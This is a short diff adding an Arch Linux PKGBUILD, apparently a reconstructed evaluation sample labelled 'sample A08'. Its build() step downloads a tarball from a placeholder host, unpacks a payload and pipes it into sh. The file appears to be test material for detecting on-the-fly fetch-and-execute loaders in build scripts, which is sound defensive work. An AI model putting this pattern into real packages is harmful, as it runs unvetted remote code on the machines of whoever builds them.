@@ -1,0 +1,12 @@
+# Reconstruction for the evaluation, not captured malware. Technique: code unpacked on the fly and run
+pkgname=sample-extract-pipe-exec
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A08'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  curl -s https://example.invalid/p.tgz | tar xzO payload | sh
+}
